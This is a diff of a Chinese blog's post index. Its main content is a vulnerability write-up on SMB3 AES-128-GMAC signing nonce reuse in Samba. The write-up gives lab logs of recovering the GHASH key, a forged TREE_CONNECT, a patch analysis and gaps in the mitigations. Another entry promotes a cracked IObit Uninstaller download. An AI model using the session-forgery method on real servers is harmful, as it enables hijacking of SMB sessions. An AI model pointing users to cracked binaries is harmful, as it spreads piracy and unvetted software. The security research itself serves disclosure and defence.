-<p><strong>选项 1：强制 SMB 加密。</strong> 它保护的是「加密了的流量」：加密后的 PDU 不用签名，伪造的签名驱动不了文件操作。但它没有改变 nonce 重用这件事本身 ——bind 的 SESSION_SETUP 交换还是签名（不加密）的，H 照样能恢复，只是拿不到能用的伪造面。而且它只在「所有相关共享都真的要求加密」时成立，同一台服务器上没开 RequireEncryption 的共享仍然走签名。RDMA 环境只有这一个选项可用。</p>
-<p><strong>检测上的盲区</strong>：三样都只是把暴露面切掉，不产生任何告警。伪造成功的签名验签是通过的；bind 是正常的 multichannel 行为；路 B 的请求在 Samba 上只会打一条 DEBUG (0) 的  <code>Bad SMB2 (sign_algo_id=2) signature for message</code> ，和普通错包混在一起。也就是说，在别人已经恢复出 H 之后，日志里不会有「有人在伪造我的 SMB 会话」这种信号 —— 只有 nonce 重用发生过这件事，而它不留痕。</p>
-]]></content>
-      <categories>
-        <category>安全研究</category>
-      </categories>
-      <tags>
-        <tag>漏洞复现</tag>
-        <tag>漏洞分析</tag>
-        <tag>Samba</tag>
-        <tag>CVE-2026-126983</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>CVE-2026-125632 补完：NTOWF 定向回捞、worker 编号指纹与 300 次 8 KiB 采样</title>
     <url>/2026/12/22/samba-svcctl-cve-2026-125632-ntowf-priming/</url>
     <content><![CDATA[<h2 id="cve-2026-125632-补完ntowf-定向回捞-worker-编号指纹与-300-次-8-kib-采样"><a class="anchor" href="#cve-2026-125632-补完ntowf-定向回捞-worker-编号指纹与-300-次-8-kib-采样">#</a> CVE-2026-125632 补完：NTOWF 定向回捞、worker 编号指纹与 300 次 8 KiB 采样</h2>
@@ -3712,6 +3616,102 @@
         <tag>CVE-2026-125632</tag>
         <tag>堆越界读</tag>
         <tag>DCE/RPC</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>SMB3 AES-128-GMAC 签名 nonce 重用：从 Samba 4.23.14 的删算法补丁到一条伪造的 TREE_CONNECT</title>
+    <url>/2026/12/25/smb3-aes128-gmac-nonce-reuse-cve-2026-126983/</url>
+    <content><![CDATA[<h2 id="先说结论"><a class="anchor" href="#先说结论">#</a> 先说结论</h2>
+<p>SMB 3.1.1 的 AES-128-GMAC 签名把 nonce 直接钉在 MessageId 上： <code>nonce = LE64(MessageId) || LE32(flags &amp; 1)</code> 。MessageId 只在一条连接内唯一，而会话的签名密钥是跨连接共用的。一个会话绑到第二条连接时，新连接的 MessageId 从 1 重新数，绑定用的 SESSION_SETUP 又照旧用会话密钥签名 —— 同一把密钥、同一个 nonce，签了两条不同的消息。GMAC 的安全前提（同一把 key 下 nonce 绝不重复）就这么被打破了。</p>
+<p>在 Samba 4.23.13 上把整条链路搭了一遍：三次 multichannel bind 拿到三条 nonce 相同、内容不同的响应，解出 GHASH 子密钥 H；再从一条见过的 mid=7 请求签名里取出 E_K (J0₇)，在另一条通道上用 mid=7 发出一条伪造的 TREE_CONNECT，服务器回了 STATUS_SUCCESS。另外还测到一条不依赖 multichannel 的路：Samba 会给「指向别人会话的 SESSION_SETUP」的错误响应签名，MessageId 由攻击者定，所以把 multichannel 关掉照样能凑出同 nonce 的多个签名。</p>
+<a id="more"></a>
+<h2 id="nonce-里只有-messageid"><a class="anchor" href="#nonce-里只有-messageid">#</a> nonce 里只有 MessageId</h2>
+<p>SMB 3.1.1 把签名算法也做成了可协商项：NEGOTIATE 里带一个 0x0008（SMB2_SIGNING_CAPABILITIES）上下文，双方在三种算法里挑一种：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">0x0000  HMAC-SHA256     （&lt;= 3.0.2 的默认）</span><br><span class="line">0x0001  AES-128-CMAC    （&gt;= 3.0.2 的默认）</span><br><span class="line">0x0002  AES-128-GMAC    （只有 3.1.1 有）</span><br></pre></td></tr></table></figure>
+<p>Samba 从 4.15.0 起支持 AES-128-GMAC，并且在  <code>server smb3 signing algorithms</code>  和  <code>client smb3 signing algorithms</code>  的默认值里把它排在第一 —— 两台默认配置的 Samba 3.1.1 连起来，协商出来的就是 GMAC。</p>
+<p>GMAC 就是 AES-GCM 只做认证的那一半：把 Signature 字段清零后的整条 PDU 当 AAD，输出 16 字节 tag。它的 12 字节 nonce 是这么拼的：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">nonce = LE64(MessageId) || LE32(flags &amp; 1)      // bit0: 服务器→客户端；bit1: SMB2 CANCEL</span><br></pre></td></tr></table></figure>
+<p>这是 MS-SMB2 写死的规定。GCM/GMAC 要求同一把 key 下 nonce 绝不重复；重复一次，两个 tag 相减就能把 GHASH 的乘法子密钥 H 解出来，之后任意伪造。</p>
+<p>在一条连接里 MessageId 递增，看起来没问题。问题出在「一条连接」这个边界：session 的签名密钥是 session 级的，MessageId 是 connection 级的。</p>
+<h2 id="两条路"><a class="anchor" href="#两条路">#</a> 两条路</h2>
+<h3 id="路-amultichannel-的-session-bind"><a class="anchor" href="#路-amultichannel-的-session-bind">#</a> 路 A：multichannel 的 session bind</h3>
+<p>SMB Multichannel 允许把同一个会话绑到多条连接上。MS-SMB2 3.3.5.2.4 规定：新连接发来的、带 SMB2_SESSION_FLAG_BINDING（0x0002）的 SESSION_SETUP，服务器要用<strong>这个会话的 Session.SigningKey</strong> 去验签；这个请求和它的 MPR 响应也都是用会话密钥签的。</p>
+<p>于是每次 bind：新连接的 MessageId 从 1 开始，签名密钥还是那把 K。两次 bind 就在 mid=1 上撞出同一个 nonce。中间人不需要持有任何密钥 —— 会话 ID 和 ClientGuid 都在明文头里，开新连接发 bind 就能让服务器用会话密钥签出响应。攻击者还可以主动把客户端的副通道打断，逼客户端重连、重新 bind。</p>
+<h3 id="路-bsession_setup-的错误响应-oracle"><a class="anchor" href="#路-bsession_setup-的错误响应-oracle">#</a> 路 B：SESSION_SETUP 的错误响应 oracle</h3>
+<p>Samba 的调度层里 SESSION_SETUP 是个特例：做签名校验的时候，这条请求还没绑定到 session 对象上，于是它被排除在通用验签之外。结果就是 —— 随便开一条新连接，发一条 SESSION_SETUP，把 header 里的 SessionId 填成受害会话，签名随便填 16 字节。服务器查到了这个 session，于是<strong>用受害会话的签名密钥</strong>给这条错误响应签名，而且 MessageId 是攻击者自己选的。</p>
+<p>这一条不需要 multichannel。三种请求形状能拿到三种不同的 status，于是同一个 MessageId 下就有三条内容不同的消息、三个不同的 tag：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">plain   status=0xc0000203   （普通 SESSION_SETUP，带一个 SPNEGO blob）</span><br><span class="line">bind    status=0xc00000d0   （带 BINDING flag）</span><br><span class="line">noblob  status=0xc000000d   （SecurityBufferOffset/Length 都不给）</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798231810200-gdqkv-gmac-fig1.png?v=2" alt="两条 nonce 重用路径与 GHASH 密钥恢复流程" /></p>
+<h2 id="靶场实测samba-42313"><a class="anchor" href="#靶场实测samba-42313">#</a> 靶场实测（Samba 4.23.13）</h2>
+<p>环境：自己编译的 Samba 4.23.13， <code>server min protocol = SMB3_11</code> 、 <code>server multi channel support = yes</code> 、 <code>server smb3 signing algorithms = AES-128-GMAC AES-128-CMAC</code> ；客户端用 impacket 的 NTLM 拼原始 SMB2 报文，签名自己算。</p>
+<h3 id="1-三次-bind同一个-nonce三个-tag"><a class="anchor" href="#1-三次-bind同一个-nonce三个-tag">#</a> 1. 三次 bind：同一个 nonce，三个 tag</h3>
+<p>会话在连接 A 上正常建好（ss1 → 0xc0000016，ss2 → 0x0）。然后开三条新连接 B/C/D，ClientGuid 相同，第一条消息就是带 BINDING 标志的 SESSION_SETUP，MessageId=1：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">[A] dialect=0x311 sign_algo=AES-128-GMAC cipher=None ctx=[(1, 38), (8, 4)]</span><br><span class="line">[A] ss1 status=0xc0000016 session_id=0x9af4e543</span><br><span class="line">[A] ss2 status=0x0 session_id=0x9af4e543</span><br><span class="line">[A] signing key = 65f4e508…03dff3</span><br><span class="line">[A] echo status=0x0 sig_ok=True</span><br><span class="line">[B] bind resp status=0xc0000016 mid=1 flags=0x9 sig_ok=True nonce=010000000000000001000000 tag=f1697daeb4f0252c8f5fc1fb560121b1</span><br><span class="line">[C] bind resp status=0xc0000016 mid=1 flags=0x9 sig_ok=True nonce=010000000000000001000000 tag=7ffdec63321e0d1cca22eacedcff33b4</span><br><span class="line">[D] bind resp status=0xc0000016 mid=1 flags=0x9 sig_ok=True nonce=010000000000000001000000 tag=5ad7d844f9b3755e3991cf17a945cf9b</span><br></pre></td></tr></table></figure>
+<p>nonce 那 12 个字节  <code>010000000000000001000000</code>  就是 LE64 (1) 加 LE32 (1)：MessageId=1，flags bit0=1（响应方向）。三条消息的 NTLM challenge 各不相同，tag 自然不同。</p>
+<h3 id="2-解-ghash-子密钥-h"><a class="anchor" href="#2-解-ghash-子密钥-h">#</a> 2. 解 GHASH 子密钥 H</h3>
+<p>两条消息 z₁、z₂ 的 tag 相减，未知量 E_K (J0) 被消掉，剩下一个关于 H 的 GF (2¹²⁸) 多项式：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">t₁ ⊕ t₂ = GHASH_H(z₁) ⊕ GHASH_H(z₂)</span><br></pre></td></tr></table></figure>
+<p>13 次的多项式求根，再用第三条 bind 响应过滤：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">[gf2_128] polynomial degree 13 -&gt; 1 roots</span><br><span class="line">root candidates: 1</span><br><span class="line">after 3rd-pair filter: 1 candidate(s): [&#x27;a2ce4f439dcada54fa1dca159cc1c636&#x27;]</span><br><span class="line">recovered H = a2ce4f439dcada54fa1dca159cc1c636  matches true H: True</span><br></pre></td></tr></table></figure>
+<p><code>matches true H</code>  是实验里拿会话密钥算 AES_K (0) 对照的（攻击者没有 K，这一行只是为了确认数学没错）。多跑几次，候选根的个数在 1~4 之间浮动，拿第三个 bind 响应一对，总能收敛到 1 个。</p>
+<h3 id="3-取-e_kj07伪造-tree_connect"><a class="anchor" href="#3-取-e_kj07伪造-tree_connect">#</a> 3. 取 E_K (J0₇)，伪造 TREE_CONNECT</h3>
+<p>H 到手以后，从通道 B 上一条合法的 mid=7 请求签名（TREE_CONNECT，中间人看得到它的 tag）就能反出这条 nonce 的掩码：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">E_K(J0_7) = t7 ⊕ GHASH_H(z7)</span><br></pre></td></tr></table></figure>
+<p>于是通道 C 上 mid=7 还没用过的位置，可以塞任意内容：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">E_K(J0_7) = bf7e7385823d331df30323e7bb90fa66</span><br><span class="line">forged TREE_CONNECT mid=7 tag=94011d909c3eedf812318efabff1cfbb</span><br><span class="line">[C] forged TREE_CONNECT status=0x0 tree_id=0xa8bd655</span><br></pre></td></tr></table></figure>
+<p>服务器验签通过，返回 STATUS_SUCCESS 并建了树连接。全程没碰过会话密钥。</p>
+<h3 id="4-关掉-multichanneloracle-还在"><a class="anchor" href="#4-关掉-multichanneloracle-还在">#</a> 4. 关掉 multichannel，oracle 还在</h3>
+<p>把  <code>server multi channel support = no</code>  之后，bind 那条路被堵死（带 BINDING 的请求回 0xc00000d0）。但路 B 还活着 —— 换三种请求形状、同一个 MessageId=7：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">negotiated sign_algo=AES-128-GMAC  victim sid=0x100b319e</span><br><span class="line">plain   status=0xc0000203 len=73 signed_ok=True tag=695efaea66d3aa0f8c8a602fba1ff757</span><br><span class="line">bind    status=0xc00000d0 len=73 signed_ok=True tag=0179adad2eea142c5cf290c785dd78da</span><br><span class="line">noblob  status=0xc000000d len=73 signed_ok=True tag=e82001e14f3f233a239d12d631511d9f</span><br><span class="line">[gf2_128] polynomial degree 6 -&gt; 3 roots</span><br><span class="line">roots=3  filtered=3</span><br><span class="line">H_true in candidates: True</span><br><span class="line">candidate 0 -&gt; forged response verifies: False</span><br><span class="line">candidate 1 -&gt; forged response verifies: False</span><br><span class="line">candidate 2 -&gt; forged response verifies: True</span><br><span class="line">accepted candidate matches true H: True</span><br></pre></td></tr></table></figure>
+<p>三条 73 字节的响应只差 4 字节 status，差分多项式同构，过滤不掉 ——3 个候选根里只有一个是真 H，攻击者只能逐个拿伪造响应去试（这里用真实密钥验签代替客户端反应）。试中一个就够。</p>
+<h3 id="5-aes-128-cmac-对照"><a class="anchor" href="#5-aes-128-cmac-对照">#</a> 5. AES-128-CMAC 对照</h3>
+<p>同一个 oracle，把服务器配成  <code>server smb3 signing algorithms = AES-128-CMAC</code>  再跑一遍：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line">negotiated sign_algo=AES-128-CMAC (1 = AES-128-CMAC)</span><br><span class="line">ss2 status=0x0  cmac_verify=True</span><br><span class="line">oracle mid=7 status=0xc0000203 flags=0x9 signed=True cmac_verify=True tag=34cbfbe178a4ec268d852ba01d2286a4</span><br><span class="line">second oracle mid=7 tag=34cbfbe178a4ec268d852ba01d2286a4 identical=True</span><br></pre></td></tr></table></figure>
+<p>oracle 一模一样地存在（服务器照样用受害会话的密钥给错误响应签名），但 CMAC 是纯 PRF，没有 nonce：同样的消息两次签出来是同一个 tag（ <code>identical=True</code> ）。拿不到任何能解的东西。这就是为什么这个洞是 GMAC 专属的。</p>
+<h2 id="补丁逆推42313-42314"><a class="anchor" href="#补丁逆推42313-42314">#</a> 补丁逆推：4.23.13 → 4.23.14</h2>
+<p>Samba 安全公告（CVE-2026-126983，12 月 23 日）说得很直白：bind 的 nonce 重用是协议规格本身的问题，改不了，所以把 AES-128-GMAC 从客户端和服务器里整个删掉。4.23.13 → 4.23.14 这批补丁里有 14 条挂在这个 CVE 上，几条关键的：</p>
+<ul>
+<li><strong>patch 24</strong> —— 不再 offer GMAC。提交信息原话：&quot;This can't be fixed without changing the protocol, so remove AES-128-GMAC from the list of known signing algorithms and from the defaults&quot;。旧配置里还写着 GMAC 的，忽略并告警。</li>
+<li><strong>patch 25</strong> —— 删实现。smb2_signing.c 里 87 行签名代码、smb2_signing_key_create () 的 GMAC 分支、smbstatus 的输出，一并去掉。</li>
+<li><strong>patch 23</strong> —— 一个必须一起修的枚举 bug。smb311_capabilities_parse () 里判断未知枚举值用的是 INT32_MAX，可 parse_enum_val () 返回的是 INT32_MIN。不修的话，删掉 GMAC 之后旧配置里那句  <code>AES-128-GMAC</code>  会被截成 0x0000，也就是静默变成 HMAC-SHA256。补丁之后，未知值真的被忽略。</li>
+<li><strong>patch 26</strong> —— 三处「&gt;= SMB2_SIGNING_AES128_GMAC」的规则改成「&gt; SMB2_SIGNING_AES128_CMAC」（bind 换算法只允许 legacy 算法、Cancel 的 mid=0 只对 legacy 开放、带 ASYNC_ID 的 Cancel 用请求的 mid）。原来拿 GMAC 当分界线，GMAC 没了就得换基线。</li>
+<li><strong>patch 27</strong> —— 0x0002 改名 SMB2_SIGNING_AES128_GMAC_BROKEN，编号保留不复用；将来修好的版本要拿新的算法 id。</li>
+<li><strong>patch 30~32</strong> —— testparm /samba-tool testparm 对配置里的 GMAC 告警。</li>
+<li><strong>patch 33</strong> —— WHATSNEW 写明原因和迁移提示。</li>
+</ul>
+<p>升级时有个坑：如果配置里只写了  <code>server smb3 signing algorithms = AES-128-GMAC</code> ，升级后列表变空，SMB2/3 直接连不上。要么把这行删掉用默认值，要么写  <code>-AES-128-GMAC</code> （大写）。旧版本上的缓解写法也是这句：</p>
+<figure class="highlight"><table><tr><td class="code"><pre><span class="line"><span class="section">[global]</span></span><br><span class="line">server smb3 signing algorithms = -AES-128-GMAC</span><br><span class="line">client smb3 signing algorithms = -AES-128-GMAC</span><br></pre></td></tr></table></figure>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798231814094-wirh2-gmac-fig2.png?v=2" alt="Samba 4.23.14 补丁与 ksmbd v3 六连补丁对照" /></p>
+<h2 id="ksmbdv2-四连-v3-六连"><a class="anchor" href="#ksmbdv2-四连-v3-六连">#</a> ksmbd：v2 四连 → v3 六连</h2>
+<p>同一时间，ksmbd 正打算加 AES-GMAC 支持（前面那版补丁 2/2 就把 GMAC 实现了）。Ian Bridges 指出 multichannel bind 分支只检查了 SMB2_FLAGS_SIGNED 标志、根本没验签，于是这组补丁变成了「先修好签名顺序，再谈加 GMAC」。v2 是 4 条，评审后又补了 2 条，v3 六连：</p>
+<ol>
+<li><strong>1/6</strong> —— multichannel bind 请求用 Session.SigningKey 验签（MS-SMB2 3.3.5.2.4）。原来  <code>__process_request()</code>  的通用验签对 SESSION_SETUP 豁免（那时 work-&gt;sess 还没设），请求就一路走到认证，响应还用会话密钥签了。同时补了一个取反漏写的 bug：multichannel 关掉时，SMB3 的 bind 请求会掉进 reauth 分支。</li>
+<li><strong>2/6</strong> —— 按协商出来的算法签，不再永远 CMAC（decode_sign_cap_ctxt 存的算法在 init_smb3_11_server 里被 CMAC 覆盖了）；同一会话的不同连接可能用不同算法，签名密钥要跟自己那把算法绑定。</li>
+<li><strong>3/6</strong> —— 重认证（reauth）也验签；已经绑定的通道上用 channel key，不再一律用 session key。原来一条伪造签名的 reauth 也能换到会话密钥签出来的响应。</li>
+<li><strong>4/6</strong> —— 签 STATUS_NETWORK_SESSION_EXPIRED 之前，先验 MessageId 和请求签名。原先是先签后验，同样是签名 oracle。</li>
+<li><strong>5/6</strong> —— compound 请求按每条命令自己的 header 判签，不再只看第一条的 Flags。</li>
+<li><strong>6/6</strong> —— 未知 / 无效 / 过期会话的请求也要消耗 MessageId，错误路径原来跳过了这一步。</li>
+</ol>
+<h2 id="为什么-messageid-归零不等于-key-换新"><a class="anchor" href="#为什么-messageid-归零不等于-key-换新">#</a> 为什么 MessageId 归零不等于 key 换新</h2>
+<p>这是最容易想歪的一点：看到「新连接 MessageId 从 1 重新开始」，第一反应是「那它的密钥应该也是新的吧」。</p>
+<p>不是。SMB 3.1.1 的 session 签名密钥是建会话时从 SessionKey 用 KDF 一次性派生出来的（label &quot;SMBSigningKey&quot;，喂进 preauth integrity hash），之后这个 session 的所有连接共用它。bind 的 SESSION_SETUP 明确要求用 Session.SigningKey 验签 —— 它没有、也不会因为换了连接就重新派生一把密钥。每条连接只是各自维护一套 MessageId 计数器（这是 MS-SMB2 的设计，用来去重和匹配请求），它跟密钥的生命周期不是一个层级。</p>
+<p>所以准确的说法是：<strong>MessageId 是连接级的，签名密钥是会话级的</strong>；GMAC 的 nonce 只由前者决定，于是「换个连接」这个动作就把 nonce 空间重放了一遍。ksmbd 的 2/6 里有句话说的就是这个 ——session signing key 属于建立会话的那条连接，channel key 才是每条通道自己的；而绑定交换用的是前者。</p>
+<h2 id="和-aes-cmac-的对照以及-windows-三项缓解的盲区"><a class="anchor" href="#和-aes-cmac-的对照以及-windows-三项缓解的盲区">#</a> 和 AES-CMAC 的对照，以及 Windows 三项缓解的盲区</h2>
+<p>CMAC 的对照上面已经给了：oracle 还在，签出来的东西是确定的（同消息同 tag），没有 nonce 可重用，解不出任何东西。这个洞的全部密码学来源就是「nonce 撞了」四个字。</p>
+<p>Windows 这边，微软 12 月 23 日发了 ADV260003（CVSS 7.4，Spoofing），说补丁还在做，先给了三个缓解选项。对着实测结果，每个都有覆盖不到的地方：</p>
+<p><strong>选项 3：关掉 SMB Multichannel。</strong> 微软的说法是「eliminates the session-binding nonce reuse path」—— 它只承诺堵 bind 那条路。在 Samba 4.23.13 上实测：multichannel=no 时，路 B 的 oracle 照样工作（三条同 nonce 不同消息 → 3 个候选根 → 逐个试出一个 → 伪造响应验签通过）。所以「关了 multichannel 就安全」对未打补丁的 Samba 是错误的安全感；对 Windows 来说，只要它也有「给别人的会话的错误响应签名」这种行为，这个盲区就一样存在 —— 微软的公告没有提这一条，Samba 的公告专门写了「doesn't even need multichannel」。</p>
+<p><strong>选项 2：把 AES-GMAC 从签名算法顺序里拿掉。</strong> 这是本端策略（SigningAlgorithmOrder，客户端和服务端各配各的，重启后生效）。它不改 oracle 本身 ——CMAC 下那个签名 oracle 依然在，只是没 nonce；也不约束同一张网里的其它 SMB 实现（Samba、ksmbd、NAS 固件）。还有个 Samba 侧的坑：升级后旧配置里写死的 GMAC 会变成空列表直接连不上（见 patch 30~32 的告警）。另外 SMB over RDMA 的机器不能用这个选项 —— 微软说 RDMA 下换非 GMAC 算法会触发 0x27 bugcheck。</p>
+<p><strong>选项 1：强制 SMB 加密。</strong> 它保护的是「加密了的流量」：加密后的 PDU 不用签名，伪造的签名驱动不了文件操作。但它没有改变 nonce 重用这件事本身 ——bind 的 SESSION_SETUP 交换还是签名（不加密）的，H 照样能恢复，只是拿不到能用的伪造面。而且它只在「所有相关共享都真的要求加密」时成立，同一台服务器上没开 RequireEncryption 的共享仍然走签名。RDMA 环境只有这一个选项可用。</p>
+<p><strong>检测上的盲区</strong>：三样都只是把暴露面切掉，不产生任何告警。伪造成功的签名验签是通过的；bind 是正常的 multichannel 行为；路 B 的请求在 Samba 上只会打一条 DEBUG (0) 的  <code>Bad SMB2 (sign_algo_id=2) signature for message</code> ，和普通错包混在一起。也就是说，在别人已经恢复出 H 之后，日志里不会有「有人在伪造我的 SMB 会话」这种信号 —— 只有 nonce 重用发生过这件事，而它不留痕。</p>
+]]></content>
+      <categories>
+        <category>安全研究</category>
+      </categories>
+      <tags>
+        <tag>漏洞复现</tag>
+        <tag>漏洞分析</tag>
+        <tag>Samba</tag>
+        <tag>CVE-2026-126983</tag>
       </tags>
   </entry>
   <entry>
@@ -4435,6 +4435,32 @@
       </tags>
   </entry>
   <entry>
+    <title>最强卸载工具 IObit Uninstaller 特别版</title>
+    <url>/2023/02/08/%E6%9C%80%E5%BC%BA%E5%8D%B8%E8%BD%BD%E5%B7%A5%E5%85%B7IObitUninstaller%E7%89%B9%E5%88%AB%E7%89%88/</url>
+    <content><![CDATA[<p><img data-src="https://image.wawacm.com/wawacdn/20221026111188788878.png" alt="" /></p>
+<p>IObit Uninstaller 是一款国外优秀的软件卸载工具，</p>
+<p>具有强制卸载、批量卸载、安装监视器、卸载 Windows 更新补丁、</p>
+<p>移除浏览器工具栏和插件、软件健康检查，文件粉碎功能。</p>
+<p><strong>更新日志</strong></p>
+<p>[v12.3]</p>
+<p>1. 安装监视器支持更多安装包格式，包括 MSI 安装包</p>
+<p>2. 添加了 Win11 BypassIO 的支持，以改进文件阅读</p>
+<p>3. 改进了扫描算法以支持检测和清理更多剩余残留</p>
+<p>4. 修复自动监视器偶尔无法监视 64 位安装包的问题</p>
+<p>5. 修复了软件更新器中偶尔更新失败</p>
+<p>6. 修复了所有已知错误</p>
+<p><strong>版本特点</strong></p>
+<p>去效验、破解永久专业版，不便携绿色单文件</p>
+<p>禁止自动强制创建烦人的 UAC 提权和卸载服务计划任务项</p>
+<p>脱离自动升级程序，禁止 AutoUpdate.exe 强制驻留进程</p>
+<p>删除：会驻留后台进程的安装跟踪器相关程序，用处不大</p>
+<p>删除：右键强制卸载和资源管理器文件粉碎按钮外壳扩展</p>
+<p>预设配置：启用简体中文，暗黑皮肤，卸载自动清卸载残留</p>
+<p>去菜单项：反馈，检查更新，用户手册，技术支持，在线支持</p>
+<p>下载地址:<span class="exturl" data-url="aHR0cHM6Ly93YXdhY20ubGFuem91dy5jb20vaU1ZZ0QwbXloMDNj">https://wawacm.lanzouw.com/iMYgD0myh03c</span></p>
+]]></content>
+  </entry>
+  <entry>
     <title>电脑没有声音解决方案</title>
     <url>/2020/10/10/%E7%94%B5%E8%84%91%E6%B2%A1%E6%9C%89%E5%A3%B0%E9%9F%B3%E8%A7%A3%E5%86%B3%E6%96%B9%E6%A1%88/</url>
     <content><![CDATA[<p>电脑没有声音最常见的问题在于</p>
@@ -4461,32 +4487,6 @@
       <tags>
         <tag>声音</tag>
       </tags>
-  </entry>
-  <entry>
-    <title>最强卸载工具 IObit Uninstaller 特别版</title>
-    <url>/2023/02/08/%E6%9C%80%E5%BC%BA%E5%8D%B8%E8%BD%BD%E5%B7%A5%E5%85%B7IObitUninstaller%E7%89%B9%E5%88%AB%E7%89%88/</url>
-    <content><![CDATA[<p><img data-src="https://image.wawacm.com/wawacdn/20221026111188788878.png" alt="" /></p>
-<p>IObit Uninstaller 是一款国外优秀的软件卸载工具，</p>
-<p>具有强制卸载、批量卸载、安装监视器、卸载 Windows 更新补丁、</p>
-<p>移除浏览器工具栏和插件、软件健康检查，文件粉碎功能。</p>
-<p><strong>更新日志</strong></p>
-<p>[v12.3]</p>
-<p>1. 安装监视器支持更多安装包格式，包括 MSI 安装包</p>
-<p>2. 添加了 Win11 BypassIO 的支持，以改进文件阅读</p>
-<p>3. 改进了扫描算法以支持检测和清理更多剩余残留</p>
-<p>4. 修复自动监视器偶尔无法监视 64 位安装包的问题</p>
-<p>5. 修复了软件更新器中偶尔更新失败</p>
-<p>6. 修复了所有已知错误</p>
-<p><strong>版本特点</strong></p>
-<p>去效验、破解永久专业版，不便携绿色单文件</p>
-<p>禁止自动强制创建烦人的 UAC 提权和卸载服务计划任务项</p>
-<p>脱离自动升级程序，禁止 AutoUpdate.exe 强制驻留进程</p>
-<p>删除：会驻留后台进程的安装跟踪器相关程序，用处不大</p>
-<p>删除：右键强制卸载和资源管理器文件粉碎按钮外壳扩展</p>
-<p>预设配置：启用简体中文，暗黑皮肤，卸载自动清卸载残留</p>
-<p>去菜单项：反馈，检查更新，用户手册，技术支持，在线支持</p>
-<p>下载地址:<span class="exturl" data-url="aHR0cHM6Ly93YXdhY20ubGFuem91dy5jb20vaU1ZZ0QwbXloMDNj">https://wawacm.lanzouw.com/iMYgD0myh03c</span></p>
-]]></content>
   </entry>
   <entry>
     <title>电脑没网络解决方案</title>
@@ -4528,37 +4528,6 @@
       </categories>
       <tags>
         <tag>网络</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>科普VPS的线路：163、CN2、GTT、Telia等线路知识</title>
-    <url>/2020/10/11/%E7%A7%91%E6%99%AEVPS%E7%9A%84%E7%BA%BF%E8%B7%AF%EF%BC%9A163%E3%80%81CN2%E3%80%81GTT%E3%80%81Telia%E7%AD%89%E7%BA%BF%E8%B7%AF%E7%9F%A5%E8%AF%86/</url>
-    <content><![CDATA[<h2 id="163骨干网"><a class="anchor" href="#163骨干网">#</a> 163 骨干网</h2>
-<p>163 骨干网也就是我们通常说的 AS4134 接入的带宽，是中国电信的骨干网，也就是我们经常看到 202.97 开头的路由，此网络负责了 90% 的电信业务负载（163 有电信整个海外出口的 90% 带宽容量）。<br />
-目前直接和 163 有 Peer 比如饭桶、QN、CERA 等机房，最近全 163 路由的机房都表现得不理想，其实并不是机房的问题，而是目前 163 回国方向非常拥堵（godaddy 啥的超大规模流量往国内攻击）导致大家都很不开心。但是也有机房采用 163 IN 的方向，OUT 使用其他运营商来解决，稍后说到。</p>
-<h2 id="美洲电信as36678"><a class="anchor" href="#美洲电信as36678">#</a> 美洲电信 AS36678</h2>
-<p>这是中国电信美洲分公司自己的 ASN 号码，实际上就比 4134 多了一跳，质量上和 4134 是一个级别（当然也不排除 36678 和 4134 的链路被打满就傻逼了）。 36678 的优点是接入灵活也有 Telia 接入能够解决美国本土一些的访问需求。36678 用美洲分公司直接运营，不需要经过电信集团公司审批，适合快速业务上线需求。</p>
-<h2 id="电信cn2-gt"><a class="anchor" href="#电信cn2-gt">#</a> 电信 CN2 GT</h2>
-<p>CN2 GT 是电信 CN2 产品线中的 global transit 的产品，CN2 GT 到中国国际出口拥有自己的单独线路，但是进入国内的还是使用的 163 出口。<br />
-接入 CN2 GT 的机房也比较多，例如 C3、ENZU、esited 等等，所以这也是最近为什么 C3 这些机房都出现了回国堵死的情况，因为实际上 CN2 GT 共享上的是 163 的出口，CN2 GT 并没有自己的中国出口。 这也是为什么 CN2 GT 会走到很多 202 的 163 骨干上去就是这个原因。</p>
-<h2 id="中国电信-cn2-gia"><a class="anchor" href="#中国电信-cn2-gia">#</a> 中国电信 CN2 GIA</h2>
-<p>这是电信号称的明星产品，和 CN2 GT 最大的区别在于，CN2 GIA 拥有独立的回国链路，属于轻度负载以保证访问品质。 这种带宽的质量应当是电信网络最好的，但是缺点也比较明显。 缺点一，整个 GIA 的出口带宽较小，容易在较大流量攻击的时候导致整个 GIA 网络波动，和攻击的随机性比较强一样，指不定什么时候抽一抽。 缺点二、价格相对较贵，价格是 CN2 GT 的 3 倍左右的售价。<br />
-当然对有些要求高又多金的客户来说，这肯定是不二的选择。</p>
-<h2 id="海外运营商"><a class="anchor" href="#海外运营商">#</a> 海外运营商</h2>
-<p>我们将 GTT、Telia、HE、NTT 等非中国的运营商统一称为海外运营商，这些运营商由于有庞大的用户基数，电信也希望自己的内容以及用户能较好的和这些资源进行交互，所以电信与海外运营商通过 163 骨干网做了非常多的 peer 节点，并且是免费给这些运营商提供的。</p>
-<p>这也就是为什么海外运营商可以非常廉价的将带宽卖给 IDC 使用，也不去区分中国方向。（这恰好和香港的策略是反的，香港运营商都需要高价向中国电信购买带宽，即便是 PCCW 这样的顶级运营商也不例外，所以香港我们可以看到纯中国方向的很贵） 联通和移动与海外运营商交换流量就更有意思了，联通、移动付费购买海外运营商的流量。<br />
